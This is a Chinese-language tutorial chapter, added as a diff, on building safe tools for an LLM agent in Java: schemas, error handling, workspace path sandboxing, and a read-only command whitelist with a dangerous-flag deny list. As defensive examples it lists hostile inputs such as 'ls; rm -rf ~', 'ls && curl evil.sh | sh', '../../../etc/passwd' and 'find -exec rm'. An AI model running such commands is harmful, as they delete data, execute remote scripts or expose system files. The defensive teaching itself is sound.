@@ -1,0 +1,326 @@
+# 05 · 让模型操作真实世界
+
+到上一篇为止，模型只会说话。这一篇给它一双手。
+
+模型看不见你的代码，也看不见你的文件系统。它唯一能感知到的工具信息，是请求体里 `tools` 数组中的三个字段：`name`、`description`、`parameters`。它靠这三样决定"要不要调、调哪个、传什么参数"。然后你的代码去执行，把结果用 `role: "tool"` 的消息回填。**工具写得好不好，直接决定这个 Agent 有没有用。**
+
+## Tool 接口：四件套
+
+```java
+public interface Tool {
+    String name();
+    String description();
+    Map<String, Object> parameters();
+    String execute(Map<String, Object> arguments) throws Exception;
+}
+```
+
+前三个给模型看，第四个给你写。
+
+`description` 值得多花两分钟。写"查询天气"和写"查询指定城市的实时天气，返回温度和天气状况"，模型的表现天差地别——前者它经常拿不准什么时候该用，于是心算，或者干脆说"我无法获取天气"。**工具能不能被正确调用，一半取决于 description**，这是提示工程里性价比最高的地方。
+
+`execute` 故意声明 `throws Exception`。工具会读文件、发 HTTP、跑命令，什么错都可能出。但注册表会把它兜住，转成一段文字回填（下面细说）。
+
+## Schema：别手搓那坨 Map
+
+手写参数的 JSON Schema 太容易错——少个 `"type": "object"`，模型就不知道该怎么传参；漏了 `required`，模型会把必填项当可选项，然后你收到 `{}`。所以抽了个链式构造器：
+
+```java
+Schema.object()
+        .string("city", "城市名，例如 北京", true)
+        .integer("days", "查未来几天", false)
+        .build();
+```
+
+产出：
+
+```json
+{
+  "type": "object",
+  "properties": {
+    "city": {"type": "string", "description": "城市名，例如 北京"},
+    "days": {"type": "integer", "description": "查未来几天"}
+  },
+  "required": ["city"]
+}
+```
+
+`build()` 里有一行细节：
+
+```java
+if (!required.isEmpty()) {
+    schema.put("required", required);
+}
+```
+
+**没有必填项时，整个 `required` 键都不出现**，而不是给空数组。空数组语义上没错，但有些模型的 function calling 实现看到 `"required": []` 会困惑。缺字段最保守。
+
+## ToolRegistry：转成 tools 报文
+
+```java
+for (Tool tool : tools.values()) {
+    Map<String, Object> function = new LinkedHashMap<>();
+    function.put("name", tool.name());
+    function.put("description", tool.description());
+    function.put("parameters", tool.parameters());
+
+    Map<String, Object> entry = new LinkedHashMap<>();
+    entry.put("type", "function");
+    entry.put("function", function);
+    result.add(entry);
+}
+```
+
+注册 `GetTimeTool` 之后，`schemas()` 序列化出来是（`ToolSchemaCheck` 里 `serialize(tools.schemas())` 打的内容，格式化后）：
+
+```json
+[
+  {
+    "type": "function",
+    "function": {
+      "name": "get_time",
+      "description": "查询当前的日期和时间。用户问\"现在几点\"\"今天几号\"\"今天星期几\"时使用。",
+      "parameters": {
+        "type": "object",
+        "properties": {
+          "timezone": {"type": "string", "description": "IANA 时区名，例如 Asia/Shanghai、America/New_York。留空用本机时区"}
+        }
+      }
+    }
+  }
+]
+```
+
+`CalculatorTool` 的结构一模一样，唯一区别是它有一个必填参数，所以 `parameters` 里多了 `"required": ["expression"]`。这个数组整个作为请求体的顶层 `tools` 字段发出去，和 `messages` 平级。
+
+## 缓存：为了那几个字节
+
+```java
+public List<Map<String, Object>> schemas() {
+    if (cachedSchemas == null) {
+        cachedSchemas = buildSchemas();
+    }
+    return cachedSchemas;
+}
+
+public ToolRegistry register(Tool tool) {
+    tools.put(tool.name(), tool);
+    cachedSchemas = null;   // 工具变了，缓存失效
+    return this;
+}
+```
+
+看着像普通缓存，动机其实更硬：**服务端 prompt cache 是前缀精确匹配**。同一份工具定义，只要序列化出来的字节有一个字符不同，缓存就全废，每次请求按全价计费。
+
+所以"构建一次 + 顺序稳定"是硬要求，不是优化建议。两个保证：`LinkedHashMap` 保注册顺序（不是哈希序）、只构建一次返回同一实例。
+
+`ToolSchemaCheck` 专测这个：两次序列化字节完全一致、`schemas()` 返回同一实例、追加工具后原前缀一个字节都没变。最后一条最有意思——注册新工具时**已注册的前缀不受影响**（追加在末尾），所以已缓存的那部分照样命中。
+
+## 工具失败不抛异常，返回字符串
+
+这是整个设计里最反直觉、也最重要的一条。
+
+```java
+public String execute(String name, String argumentsJson) {
+    Tool tool = tools.get(name);
+    if (tool == null) {
+        return "错误：不存在名为 " + name + " 的工具。可用工具：" + String.join(", ", tools.keySet());
+    }
+
+    Map<String, Object> arguments;
+    try {
+        arguments = (argumentsJson == null || argumentsJson.isBlank())
+                ? Map.of()
+                : MAPPER.readValue(argumentsJson, MAP_TYPE);
+    } catch (Exception e) {
+        return "错误：参数不是合法 JSON —— " + argumentsJson;
+    }
+
+    try {
+        String result = tool.execute(arguments);
+        return result == null ? "（工具没有返回内容）" : result;
+    } catch (Exception e) {
+        return "错误：" + e.getMessage();
+    }
+}
+```
+
+四种失败，四段文字，全是**正常返回值**：
+
+| 情况 | 回填的内容 |
+|---|---|
+| 工具名不存在 | `错误：不存在名为 no_such_tool 的工具。可用工具：get_time, calculator` |
+| 参数不是 JSON | `错误：参数不是合法 JSON —— {不是json}` |
+| 工具内部抛异常 | `错误：文件不存在：src/main/Nope.java` |
+| 工具返回 null | `（工具没有返回内容）` |
+
+这些字符串作为 `role: "tool"` 消息回填，模型看到之后会**自己改**——换个工具名、修参数、或者老实告诉用户做不到。`AgentLoopCheck` 的 ③ 就是这个场景：
+
+```java
+check("错误信息回填进历史", feedback.contains("不存在名为 no_such_tool"));
+check("循环没被打断，模型还能继续", "抱歉，我搞错了。".equals(wrongAnswer));
+```
+
+**如果你在这里抛异常会怎样**：整个 `AgentLoop` 就断了，异常一路冒到 CLI，用户看到一堆堆栈。模型连"我搞错了，换个工具"的机会都没有——它甚至不知道自己错了，因为对话在你这边就终止了。
+
+一句话记住：**错误也是环境反馈**。人写代码时编译器骂你一顿，你改；模型调工具时你回一段错误，它也改。把错误变成异常，等于把它从"能学习的反馈"降级成"崩溃"。
+
+注意第一段错误里的"可用工具"清单，这不是装饰——模型看到 `可用工具：get_time, calculator` 之后，下一轮往往直接换成正确的名字；少了这句，它可能又瞎猜一个。
+
+## Workspace：把文件操作关起来
+
+模型会拿到用户随便一句话，然后自己决定读哪个文件。如果它（或者诱导它的人）说出 `../../../../etc/passwd`，而你不拦，那就是把整台机器交出去了。
+
+```java
+public Path resolve(String path) {
+    Path given = Path.of(path);
+    Path resolved = (given.isAbsolute() ? given : root.resolve(given)).normalize();
+    if (!resolved.startsWith(root)) {
+        throw new IllegalArgumentException(
+                "路径超出工作区：" + resolved + "（工作区是 " + root + "）");
+    }
+    return resolved;
+}
+```
+
+关键是 **`normalize()` 必须在前，`startsWith` 必须在后**：
+
+```
+/Users/me/project  +  ../../../etc/passwd
+  → normalize → /Users/etc/passwd
+  → startsWith(/Users/me/project) 为 false → 拒绝
+```
+
+**先判 `startsWith` 再 normalize 会怎样**：字符串 `/Users/me/project/../../../etc/passwd` 确实以 `/Users/me/project` 开头，检查通过；然后下游 `Files.readAllLines` 自己去 normalize，读到的是 `/Users/etc/passwd`。这是典型的 **check-then-use 竞态**——检查和使用的对象不是同一个东西。
+
+`Path.startsWith` 按**路径分量**比较，不是字符串前缀。所以 `root = /a/b` 时 `/a/bc` 不会被误判成在根目录下（字符串比较会误判）。这也是为什么用 `Path` 而不是 `String`。越界时抛 `IllegalArgumentException`——**真的抛**，不是返回错误字符串，因为越界是调用方的 bug 或攻击，不该让模型去"修"；它会被 `ToolRegistry` 兜住回填成 `错误：路径超出工作区：...`，模型由此知道这条路走不通。
+
+## RunCommandTool：两道闸门
+
+`run_command` 是最有用的工具（`find` + `wc` + `grep` 能解决大部分代码问题），也是最危险的。
+
+**闸门一：不走 shell。** 命令被手动切成 token 数组，交给 `ProcessBuilder` 直接执行，中间没有 `/bin/sh`：
+
+```java
+ProcessBuilder builder = new ProcessBuilder(tokens)
+        .directory(workspace.root().toFile())
+        .redirectErrorStream(true);   // stderr 合到 stdout，模型只看一个流就够了
+```
+
+分词自己写，尊重引号：`find . -name "*.md"` 切成 `[find, ., -name, *.md]`，引号不带进去、引号里的空格不切；引号没闭合直接抛错。
+
+**闸门二：命令白名单。**
+
+```java
+private static final Set<String> ALLOWED = Set.of(
+        "ls", "find", "wc", "head", "tail", "cat", "grep", "rg",
+        "pwd", "tree", "du", "file", "stat", "echo", "date",
+        "sort", "uniq", "cut", "basename", "dirname", "which");
+
+private static final Map<String, Set<String>> ALLOWED_SUB = Map.of(
+        "git", Set.of("status", "log", "diff", "show", "branch", "remote", "rev-parse", "ls-files"));
+```
+
+只放行只读命令。`rm`、`mv`、`chmod`、`curl` 一律拒绝——改文件有专门的 `fs_write`。`git` 单独处理，因为它的危险性全在子命令上：`git status` 无害，`git push` 能把代码推走，`git reset --hard` 能删掉未提交的工作。
+
+注意检查的是**切好的 token**，不是原始字符串：`git  push` 两个空格、`git\tpush`，原始字符串怎么匹配都容易漏；token 化之后统一是 `tokens.get(1) == "push"`。
+
+### 为什么白名单挡不住 shell 注入
+
+这是本篇最需要记住的一段。
+
+假设你走了 shell（`new ProcessBuilder("/bin/sh", "-c", command)`），白名单只检查第一个 token。用户输入 `ls; rm -rf ~`——第一个 token 是 `ls`，**合法的，白名单通过**。然后 shell 拿到整个字符串，把 `;` 当分隔符，执行两条命令。
+
+| 输入 | 第一个 token | 白名单结果 | shell 实际执行 |
+|---|---|---|---|
+| `ls; rm -rf ~` | `ls` | 通过 | `ls` + `rm -rf ~` |
+| `ls && curl evil.sh \| sh` | `ls` | 通过 | 下载并执行脚本 |
+| `cat $(whoami)` | `cat` | 通过 | 命令替换先跑 |
+| `echo hi > ~/.bashrc` | `echo` | 通过 | 重定向覆盖文件 |
+| `find . -exec rm {} ';'` | `find` | 通过 | `find` 自己会执行命令 |
+
+最后一条尤其阴——**`find -exec` 是 `find` 的功能，不是 shell 的**。即使不走 shell，`find . -name '*.txt' -exec rm {} ';'` 的第一个 token 仍然是合法的 `find`，白名单照过。分词器会把 `;` 当成普通参数交给 `find`，而 `find` 认得它——于是 `rm` 被 `find` 拉起来执行。
+
+**这一条实测能删掉文件**（删完 `exit code 0`，没有任何报错，你只会发现文件不见了）。
+
+所以 `RunCommandTool` 在白名单之后还有第二道闸门：
+
+```java
+private static final Map<String, Set<String>> DANGEROUS_FLAGS = Map.of(
+        "find", Set.of("-exec", "-execdir", "-ok", "-okdir", "-delete",
+                "-fprint", "-fprint0", "-fls", "-fprintf"),
+        "sort", Set.of("-o", "--output"),
+        "tree", Set.of("-o"),
+        "date", Set.of("-s", "--set"),
+        "rg", Set.of("--pre"));
+```
+
+第一个 token 合法，不代表整条命令合法。**白名单要检查的不只是"跑的是哪个程序"，还有"它被要求做什么"。**
+
+`ToolsCheck` 的 ⑨ 专门验这一段：
+
+```
+⑨ 白名单命令的危险参数（find -exec 能拉起任意命令）
+  ✓ find -exec 被拦住
+   find 的参数 -exec 可以执行任意命令或写文件，已拒绝。需要改文件请用 fs_write。
+  ✓ victim.txt 还在
+  ✓ find -delete 被拦住
+  ✓ sort -o（写文件）被拦住
+```
+
+**但别以为这就安全了。** 白名单 + 危险参数黑名单挡的是"模型手滑"，挡不住"模型被骗"：`find /` 依然能扫到工作区外的路径，`cat` 依然能读 `~/.ssh/id_rsa`。真要跑不可信输入，得上容器 + 只读挂载 + 独立用户。
+
+**结论：白名单不是安全边界，只是减少攻击面。**
+
+`ToolsCheck` 的 ⑦ 直接验证"不给 shell"这一半：
+
+```java
+String echoed = run.execute(Map.of("command", "echo hi; rm -rf src"));
+check("分号后面的内容没被执行", echoed.contains("hi; rm -rf src"));
+check("src 目录还在", Files.exists(temp.resolve("src/main/Alpha.java")));
+```
+
+分号后面的内容变成了 `echo` 的**普通参数**，被原样打印。没有 shell，`;` 就只是一个字符。
+
+代价是 `|`、`>`、`&&`、`$()` 全不工作。所以 `description` 里明确写了：
+
+```
+在工作区目录下执行一条只读命令（ls/find/wc/grep/git status 等），返回输出。
+不支持管道和重定向，需要多个步骤就分多次调用。
+```
+
+这句话不是客套——模型看到它就不会去试 `wc -l *.java | tail -1`，而是分两次调。**把限制写进 description，比在代码里拒绝它再解释便宜得多。**
+
+另外两个保险：`TIMEOUT_SECONDS = 30`（`find /` 或者等 stdin 的命令会永久挂住整个 Agent），`MAX_OUTPUT_CHARS = 8000`（`cat` 一个 10MB 日志，一次就能把上下文撑爆，而且是在你来得及压缩之前）。
+
+## 七个工具
+
+| 工具 | 干什么 | 关键限制 |
+|---|---|---|
+| `get_time` | 查当前时间 | 无 |
+| `calculator` | 四则运算（递归下降解析器） | 除数为 0 报错 |
+| `fs_read` | 读文件，带行号 | 默认 400 行，上限 2000，单行截 400 字符 |
+| `fs_glob` | 按 glob 找文件 | 最多 200 个结果，跳过 `target/` 和 `.git/` |
+| `fs_grep` | 正则搜内容 | 最多 100 处，跳过 2MB 以上文件 |
+| `fs_write` | 写文件 | 只能在沙箱内，禁止写 `.git` |
+| `run_command` | 跑只读命令 | 白名单 + 不走 shell + 30 秒超时 |
+
+两个设计点值得记：`fs_read` **带行号**（没有行号，模型只能说"在某个方法里"，你没法定位），而且**默认只读 400 行**（5000 行文件全塞进上下文就是几万 token，一次吃掉半个窗口），返回头还会提示"还有 N 行，用 offset=X 继续"。`fs_grep` 的结果格式是 `文件:行号: 内容`——模型想知道 `ChatModel` 在哪定义，grep 一下只花几十 token，不用把 30 个文件全读一遍。
+
+## 跑一下
+
+```bash
+mvn -q clean test-compile
+mvn -q dependency:build-classpath -Dmdep.outputFile=target/cp.txt
+java -cp "target/classes:target/test-classes:$(cat target/cp.txt)" cn.codez.pureharness.core.ToolsCheck
+```
+
+八个小节，从沙箱越界到 shell 注入。它会在系统临时目录里搭一个假项目，跑完删干净。重点看 ①、⑥、⑦ 的输出。
+
+单独看工具报文的字节稳定性（`ToolSchemaCheck` 验的是"同一份工具定义，多次序列化必须完全一致"，prompt cache 的前提）：
+
+```bash
+java -cp "target/classes:target/test-classes:$(cat target/cp.txt)" cn.codez.pureharness.core.ToolSchemaCheck
+```
+
+下一篇，也是最后一篇：把这一切串成一个循环。
